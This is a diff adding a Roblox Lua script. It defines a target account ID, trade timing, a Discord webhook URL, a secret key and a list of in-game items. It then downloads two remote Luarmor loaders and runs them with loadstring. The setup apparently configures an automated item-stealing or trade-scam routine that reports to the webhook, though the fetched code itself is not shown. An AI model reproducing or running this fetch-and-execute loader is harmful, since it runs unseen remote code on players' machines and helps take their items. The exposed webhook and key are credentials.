@@ -1,0 +1,36 @@
+getgenv().SECRET_KEY = "mrr_ec7f572404c24641a4be5f8fc6d1451b"
+getgenv().TARGET_ID = 8719974277
+getgenv().DELAY_STEP = 1      
+getgenv().TRADE_CYCLE_DELAY = 2
+getgenv().DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1482470131715276881/gHMkHIwYkHYJvmu9xvpN1n-PdRcLIK9xullk5dK4QcefJzr8iU0Sk13PfpXNHu0GnKTh"
+getgenv().TARGET_BRAINROTS = {
+    ["Meowl"] = true,
+    ["Skibidi Toilet"] = true,
+    ["Strawberry Elephant"] = true,
+    ["Ketchuru and Musturu"] = true,
+    ["Garama and Madundung"] = true,
+    ["Burguro And Fryuro"] = true,
+    ["Capitano Moby"] = true,
+    ["Cerberus"] = true,
+    ["Dragon Cannelloni"] = true,
+    ["Ginger Gerat"] = true,
+    ["Spooky and Pumpky"] = true,
+    ["Fragrama and Chocrama"] = true,
+    ["La Casa Boo"] = true,
+    ["Los Sekolahs"] = true,
+    ["Reinito Sleighito"] = true,
+    ["Ketupat Bros"] = true,
+    ["Cooki and Milki"] = true,
+    ["Rosey and Teddy"] = true,
+    ["Popcuru and Fizzuru"] = true,
+    ["La Supreme Combinasion"] = true,
+    ["Dragon Gingerini"] = true,
+    ["Headless Horseman"] = true,
+    ["Hydra Dragon Cannelloni"] = true
+}
+task.spawn(function()
+loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/fbcd1d25889a843297107dea3642044d.lua"))()
+end)
+task.spawn(function()
+loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/92104c7c93f1ebc4e36da3f147971fd2.lua"))()
+end)
